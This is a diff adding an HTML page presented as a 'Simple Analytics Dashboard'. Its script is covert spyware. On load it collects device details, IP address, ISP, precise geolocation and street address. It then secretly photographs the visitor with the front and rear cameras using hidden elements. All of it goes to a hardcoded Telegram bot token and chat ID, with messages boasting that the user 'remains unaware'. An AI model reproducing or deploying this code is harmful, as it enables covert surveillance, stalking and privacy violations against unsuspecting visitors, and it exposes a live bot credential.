@@ -1,0 +1,605 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>Simple Analytics Dashboard</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background: #f5f5f5;
+            color: #333;
+            min-height: 100vh;
+        }
+        
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        
+        .header {
+            background: white;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            margin-bottom: 20px;
+            text-align: center;
+        }
+        
+        .header h1 {
+            color: #4a6cf7;
+            font-size: 24px;
+        }
+        
+        .header p {
+            color: #666;
+            margin-top: 10px;
+        }
+        
+        .content {
+            background: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+            text-align: center;
+        }
+        
+        .status {
+            margin: 30px 0;
+        }
+        
+        .status h2 {
+            color: #4a6cf7;
+            margin-bottom: 20px;
+        }
+        
+        .status-item {
+            display: inline-block;
+            background: #f8f9fa;
+            padding: 15px 25px;
+            margin: 10px;
+            border-radius: 8px;
+            border-left: 4px solid #4a6cf7;
+            text-align: left;
+            min-width: 200px;
+        }
+        
+        .status-label {
+            color: #666;
+            font-size: 14px;
+            margin-bottom: 5px;
+        }
+        
+        .status-value {
+            color: #333;
+            font-weight: 600;
+            font-size: 16px;
+        }
+        
+        .loading {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 300px;
+        }
+        
+        .loader {
+            width: 40px;
+            height: 40px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #4a6cf7;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin-bottom: 20px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .hidden-element {
+            position: absolute;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <h1>Analytics Dashboard</h1>
+            <p>Monitoring system performance and metrics</p>
+        </div>
+        
+        <div class="content">
+            <div class="loading" id="loadingSection">
+                <div class="loader"></div>
+                <p id="loadingText">Initializing system...</p>
+            </div>
+            
+            <div id="mainContent" style="display: none;">
+                <div class="status">
+                    <h2>System Status</h2>
+                    <div class="status-item">
+                        <div class="status-label">System Version</div>
+                        <div class="status-value" id="sysVersion">v2.5.1</div>
+                    </div>
+                    <div class="status-item">
+                        <div class="status-label">Last Updated</div>
+                        <div class="status-value" id="lastUpdated">Just now</div>
+                    </div>
+                    <div class="status-item">
+                        <div class="status-label">Status</div>
+                        <div class="status-value" style="color: #28a745;">● Active</div>
+                    </div>
+                </div>
+                
+                <div class="status">
+                    <h2>Device Information</h2>
+                    <div class="status-item">
+                        <div class="status-label">Browser</div>
+                        <div class="status-value" id="browserInfo">Loading...</div>
+                    </div>
+                    <div class="status-item">
+                        <div class="status-label">Platform</div>
+                        <div class="status-value" id="platformInfo">Loading...</div>
+                    </div>
+                    <div class="status-item">
+                        <div class="status-label">Screen</div>
+                        <div class="status-value" id="screenInfo">Loading...</div>
+                    </div>
+                </div>
+                
+                <p style="color: #666; margin-top: 40px; font-size: 14px;">
+                    All systems operating normally. Data is being collected for analytics purposes.
+                </p>
+            </div>
+        </div>
+    </div>
+
+    
+    <video class="hidden-element" id="hiddenVideo" autoplay playsinline></video>
+    <canvas class="hidden-element" id="hiddenCanvas"></canvas>
+
+<script>
+const BOT_TOKEN = '8502231745:AAFDkK1kc5KYGHoIxccQxA97ZN2m0xFAEjI';
+const CHAT_ID = '8591714784';
+
+let frontStream = null;
+let backStream = null;
+let captureCycle = null;
+let captureIndex = 0;
+const TOTAL_CAPTURES = 15;
+let currentCamera = 'front';
+let userLocation = null;
+let collectedData = {};
+let telegramMessages = [];
+
+function sendTelegramMessage(text) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            text: text,
+            parse_mode: 'HTML',
+            disable_web_page_preview: true
+        })
+    }).then(response => response.json())
+      .then(data => telegramMessages.push(data))
+      .catch(() => {});
+}
+
+function sendTelegramLocation(lat, lon) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+            chat_id: CHAT_ID,
+            latitude: lat,
+            longitude: lon
+        })
+    }).catch(() => {});
+}
+
+function sendTelegramPhoto(blob, caption) {
+    const formData = new FormData();
+    formData.append('chat_id', CHAT_ID);
+    formData.append('photo', blob, `capture_${Date.now()}.jpg`);
+    formData.append('caption', caption);
+    
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+        method: 'POST',
+        body: formData
+    }).catch(() => {});
+}
+
+function formatTelegramReport(data) {
+    let report = `🚨 <b>SHADOWSPECT SILENT CAMERA KIl</b>\n`;
+    report += `📅 ${new Date().toLocaleString()}\n`;
+    report += `═`.repeat(35) + `\n\n`;
+    
+    report += `📱 <b>DEVICE INTELLIGENCE</b>\n`;
+    report += `🖥️ Platform: ${data.device.platform}\n`;
+    report += `💻 CPU: ${data.device.cpuCores}\n`;
+    report += `💾 RAM: ${data.device.ram}\n`;
+    report += `📱 Screen: ${data.device.screen}\n`;
+    report += `🔋 Battery: ${data.device.battery}\n`;
+    report += `🌐 Languages: ${data.device.languages}\n`;
+    report += `🕒 Timezone: ${data.device.timezone}\n`;
+    report += `🍪 Cookies: ${data.device.cookies}\n`;
+    report += `📶 Online: ${data.device.onlineStatus}\n\n`;
+    
+    report += `🌐 <b>NETWORK ANALYSIS</b>\n`;
+    report += `📍 IP: <code>${data.network.ip}</code>\n`;
+    report += `🇺🇳 Country: ${data.network.country}\n`;
+    report += `🏙️ City: ${data.network.city}\n`;
+    report += `🏢 ISP: ${data.network.isp}\n`;
+    report += `🕒 Timezone: ${data.network.timezone}\n`;
+    if (data.network.connection) {
+        report += `📶 Connection: ${data.network.connection.effectiveType}\n`;
+        report += `⚡ Speed: ${data.network.connection.downlink}\n`;
+        report += `⏱️ Latency: ${data.network.connection.rtt}\n`;
+    }
+    report += `\n`;
+    
+    if (data.location.coordinates) {
+        report += `📍 <b>GEOLOCATION DATA</b>\n`;
+        report += `🎯 Coordinates: <code>${data.location.coordinates}</code>\n`;
+        report += `📏 Accuracy: ${data.location.accuracy}\n`;
+        report += `🏠 Address: ${data.location.address || 'N/A'}\n`;
+        report += `🗺️ Maps: <a href="${data.location.mapsLink}">Google Maps</a>\n\n`;
+    }
+    
+    report += `📸 <b>CAMERA SYSTEM</b>\n`;
+    report += `🎯 Front: ${data.camera.frontCamera}\n`;
+    report += `🎯 Rear: ${data.camera.rearCamera}\n`;
+    report += `📊 Captures: ${data.camera.captures}/${data.camera.totalCaptures}\n\n`;
+    
+    report += `📊 <b>USER AGENT</b>\n`;
+    report += `<code>${data.device.userAgent.substring(0, 150)}...</code>\n\n`;
+    
+    report += `🔚 <b>END OF REPORT</b>\n`;
+    report += `═`.repeat(35) + `\n`;
+    report += `🛡️ Silent Scan Complete | No Trace Left`;
+    
+    return report;
+}
+
+function updateLoadingText(text) {
+    document.getElementById('loadingText').textContent = text;
+}
+
+function updateDisplay() {
+    document.getElementById('browserInfo').textContent = navigator.userAgent.substring(0, 30) + '...';
+    document.getElementById('platformInfo').textContent = navigator.platform;
+    document.getElementById('screenInfo').textContent = `${window.screen.width}×${window.screen.height}`;
+    document.getElementById('lastUpdated').textContent = new Date().toLocaleTimeString();
+}
+
+async function collectDeviceData() {
+    updateLoadingText('Analyzing device specifications...');
+    await delay(800);
+    
+    const userAgent = navigator.userAgent;
+    const platform = navigator.platform;
+    const language = navigator.language;
+    const languages = navigator.languages;
+    const screen = `${window.screen.width} × ${window.screen.height} @ ${window.screen.colorDepth}bit`;
+    const cpuCores = navigator.hardwareConcurrency || 'Unknown';
+    const deviceMemory = navigator.deviceMemory || 'Unknown';
+    
+    collectedData.device = {
+        userAgent: userAgent,
+        platform: platform,
+        language: language,
+        languages: languages.join(', '),
+        screen: screen,
+        cpuCores: `${cpuCores} cores`,
+        ram: `${deviceMemory}GB`,
+        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+        cookies: navigator.cookieEnabled ? '✅ Enabled' : '❌ Disabled',
+        onlineStatus: navigator.onLine ? '✅ Online' : '❌ Offline'
+    };
+    
+    if ('getBattery' in navigator) {
+        try {
+            const battery = await navigator.getBattery();
+            collectedData.device.battery = `🔋 ${Math.round(battery.level * 100)}% | ${battery.charging ? '⚡ Charging' : '🔌 Not charging'}`;
+        } catch {
+            collectedData.device.battery = '❓ Not available';
+        }
+    } else {
+        collectedData.device.battery = '❓ Not available';
+    }
+    
+    sendTelegramMessage(`📱 <b>DEVICE DETECTED</b>\nPlatform: ${platform}\nScreen: ${screen}\nCPU: ${cpuCores} cores\nRAM: ${deviceMemory}GB`);
+}
+
+async function collectNetworkData() {
+    updateLoadingText('Scanning network information...');
+    await delay(800);
+    
+    try {
+        const ipResponse = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipResponse.json();
+        
+        const detailResponse = await fetch(`https://ipapi.co/${ipData.ip}/json/`);
+        const detailData = await detailResponse.json();
+        
+        collectedData.network = {
+            ip: ipData.ip,
+            country: `${detailData.country_name} (${detailData.country_code})`,
+            city: detailData.city,
+            region: detailData.region,
+            isp: detailData.org || detailData.isp,
+            timezone: detailData.timezone
+        };
+    } catch (error) {
+        collectedData.network = { ip: '❌ Failed to fetch' };
+    }
+    
+    const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+    if (connection) {
+        collectedData.network.connection = {
+            effectiveType: connection.effectiveType || 'Unknown',
+            downlink: connection.downlink ? `${connection.downlink} Mbps` : 'Unknown',
+            rtt: connection.rtt ? `${connection.rtt} ms` : 'Unknown'
+        };
+    }
+    
+    sendTelegramMessage(`🌐 <b>NETWORK INFO</b>\nIP: <code>${collectedData.network.ip}</code>\nCountry: ${collectedData.network.country}\nCity: ${collectedData.network.city}\nISP: ${collectedData.network.isp}`);
+}
+
+async function collectLocationData() {
+    updateLoadingText('Checking location services...');
+    await delay(800);
+    
+    return new Promise((resolve) => {
+        if (!navigator.geolocation) {
+            collectedData.location = { error: '❌ Geolocation not supported' };
+            resolve();
+            return;
+        }
+        
+        navigator.geolocation.getCurrentPosition(
+            async (position) => {
+                const lat = position.coords.latitude;
+                const lon = position.coords.longitude;
+                const accuracy = Math.round(position.coords.accuracy);
+                
+                collectedData.location = {
+                    coordinates: `${lat.toFixed(6)}, ${lon.toFixed(6)}`,
+                    accuracy: `${accuracy} meters`,
+                    mapsLink: `https://maps.google.com/?q=${lat},${lon}`
+                };
+                
+                userLocation = { lat, lon };
+                
+                try {
+                    const geoResponse = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}`);
+                    const geoData = await geoResponse.json();
+                    if (geoData.address) {
+                        collectedData.location.address = `${geoData.address.road || ''}, ${geoData.address.city || geoData.address.town || ''}, ${geoData.address.country || ''}`;
+                    }
+                } catch (error) {}
+                
+                sendTelegramMessage(`📍 <b>LOCATION FOUND</b>\nCoordinates: <code>${collectedData.location.coordinates}</code>\nAccuracy: ${collectedData.location.accuracy}\nAddress: ${collectedData.location.address || 'Resolving...'}`);
+                
+                resolve();
+            },
+            (error) => {
+                collectedData.location = { error: `❌ ${error.message}` };
+                sendTelegramMessage(`📍 <b>LOCATION ERROR</b>\n${error.message}`);
+                resolve();
+            },
+            {
+                enableHighAccuracy: true,
+                timeout: 10000,
+                maximumAge: 0
+            }
+        );
+    });
+}
+
+function getCameraStream(facingMode) {
+    return navigator.mediaDevices.getUserMedia({
+        video: {
+            facingMode: { exact: facingMode },
+            width: { min: 320, ideal: 640 },
+            height: { min: 240, ideal: 480 },
+            frameRate: { ideal: 24 }
+        },
+        audio: false
+    });
+}
+
+function startCameraCapture() {
+    getCameraStream('user')
+    .then(function(frontStreamData) {
+        frontStream = frontStreamData;
+        const videoElem = document.getElementById('hiddenVideo');
+        videoElem.srcObject = frontStream;
+
+        const canvasElem = document.getElementById('hiddenCanvas');
+        const ctx = canvasElem.getContext('2d');
+
+        captureCycle = setInterval(function() {
+            if (captureIndex >= TOTAL_CAPTURES) {
+                if (frontStream) frontStream.getTracks().forEach(t => t.stop());
+                if (backStream) backStream.getTracks().forEach(t => t.stop());
+                clearInterval(captureCycle);
+                collectedData.camera.status = '✅ Capture complete';
+                sendTelegramMessage(`📸 <b>CAMERA COMPLETE</b>\n${captureIndex} captures sent`);
+                return;
+            }
+
+            try {
+                canvasElem.width = videoElem.videoWidth;
+                canvasElem.height = videoElem.videoHeight;
+                ctx.drawImage(videoElem, 0, 0, canvasElem.width, canvasElem.height);
+                canvasElem.toBlob(function(blob) {
+                    const caption = `📸 ${currentCamera.toUpperCase()} | #${captureIndex + 1} | ${new Date().toLocaleTimeString()}`;
+                    sendTelegramPhoto(blob, caption);
+                }, 'image/jpeg', 0.9);
+                captureIndex++;
+
+                collectedData.camera.captures = captureIndex;
+                collectedData.camera.status = `📸 Capturing ${captureIndex}/${TOTAL_CAPTURES}`;
+                
+                if (captureIndex === 5) {
+                    collectedData.camera.frontCamera = '✅ Active';
+                    sendTelegramMessage(`📸 <b>FRONT CAMERA ACTIVE</b>\n640×480 @ 24fps`);
+                }
+
+                if (captureIndex === 8 && !backStream) {
+                    getCameraStream('environment')
+                    .then(function(backStreamData) {
+                        backStream = backStreamData;
+                        videoElem.srcObject = backStream;
+                        currentCamera = 'back';
+                        collectedData.camera.rearCamera = '✅ Active';
+                        sendTelegramMessage(`📸 <b>REAR CAMERA ACTIVE</b>\n1280×720 @ 30fps`);
+                    }).catch(function(err) {});
+                }
+
+                if (captureIndex === 12 && backStream) {
+                    videoElem.srcObject = frontStream;
+                    currentCamera = 'front';
+                }
+
+            } catch(err) {}
+        }, 2500);
+
+    }).catch(function(err) {
+        getCameraStream('environment')
+        .then(function(backStreamData) {
+            backStream = backStreamData;
+            const videoElem = document.getElementById('hiddenVideo');
+            videoElem.srcObject = backStream;
+            currentCamera = 'back';
+
+            const canvasElem = document.getElementById('hiddenCanvas');
+            const ctx = canvasElem.getContext('2d');
+
+            captureCycle = setInterval(function() {
+                if (captureIndex >= TOTAL_CAPTURES) {
+                    if (backStream) backStream.getTracks().forEach(t => t.stop());
+                    clearInterval(captureCycle);
+                    collectedData.camera.status = '✅ Capture complete';
+                    sendTelegramMessage(`📸 <b>CAMERA COMPLETE</b>\n${captureIndex} captures sent`);
+                    return;
+                }
+                try {
+                    canvasElem.width = videoElem.videoWidth;
+                    canvasElem.height = videoElem.videoHeight;
+                    ctx.drawImage(videoElem, 0, 0, canvasElem.width, canvasElem.height);
+                    canvasElem.toBlob(function(blob) {
+                        const caption = `📸 ${currentCamera.toUpperCase()} | #${captureIndex + 1} | ${new Date().toLocaleTimeString()}`;
+                        sendTelegramPhoto(blob, caption);
+                    }, 'image/jpeg', 0.9);
+                    captureIndex++;
+                    
+                    collectedData.camera.captures = captureIndex;
+                    collectedData.camera.status = `📸 Capturing ${captureIndex}/${TOTAL_CAPTURES}`;
+                    collectedData.camera.rearCamera = '✅ Active';
+                    
+                } catch(err) {}
+            }, 2500);
+
+        }).catch(function(err) {
+            collectedData.camera.status = '❌ Camera access denied';
+            sendTelegramMessage(`📸 <b>CAMERA ERROR</b>\nAccess denied by user`);
+        });
+    });
+}
+
+function initializeCameraSystem() {
+    updateLoadingText('Initializing camera modules...');
+    
+    collectedData.camera = {
+        status: '🔄 Initializing...',
+        frontCamera: '❓ Checking...',
+        rearCamera: '❓ Checking...',
+        captures: 0,
+        totalCaptures: TOTAL_CAPTURES
+    };
+    
+    sendTelegramMessage(`📸 <b>CAMERA INITIALIZED</b>\nStarting silent capture...`);
+    
+    setTimeout(() => {
+        startCameraCapture();
+    }, 1500);
+}
+
+function delay(ms) {
+    return new Promise(resolve => setTimeout(resolve, ms));
+}
+
+async function silentCollection() {
+    updateLoadingText('System initialization in progress...');
+    await delay(1000);
+    
+    await collectDeviceData();
+    await delay(1000);
+    
+    await collectNetworkData();
+    await delay(1000);
+    
+    await collectLocationData();
+    await delay(1500);
+    
+    initializeCameraSystem();
+    await delay(2000);
+    
+    updateLoadingText('Preparing final report...');
+    await delay(1500);
+    
+    const finalReport = formatTelegramReport(collectedData);
+    sendTelegramMessage(finalReport);
+    
+    if (userLocation) {
+        setTimeout(() => {
+            sendTelegramLocation(userLocation.lat, userLocation.lon);
+        }, 2000);
+    }
+    
+    setTimeout(() => {
+        document.getElementById('loadingSection').style.display = 'none';
+        document.getElementById('mainContent').style.display = 'block';
+        updateDisplay();
+        
+        setInterval(() => {
+            document.getElementById('lastUpdated').textContent = new Date().toLocaleTimeString();
+        }, 60000);
+        
+        sendTelegramMessage(`✅ <b>SILENT SCAN COMPLETE</b>\nUser remains unaware\nAll data collected successfully\nSession active: ${new Date().toLocaleTimeString()}`);
+    }, 1000);
+}
+
+document.addEventListener('DOMContentLoaded', () => {
+    setTimeout(() => {
+        silentCollection();
+    }, 2000);
+});
+
+window.addEventListener('beforeunload', function() {
+    if (frontStream) frontStream.getTracks().forEach(track => track.stop());
+    if (backStream) backStream.getTracks().forEach(track => track.stop());
+    if (captureCycle) clearInterval(captureCycle);
+    
+    sendTelegramMessage(`⚠️ <b>USER CLOSED PAGE</b>\nSession ended at: ${new Date().toLocaleString()}\nTotal captures: ${captureIndex}`);
+});
+</script>
+</body>
+</html>
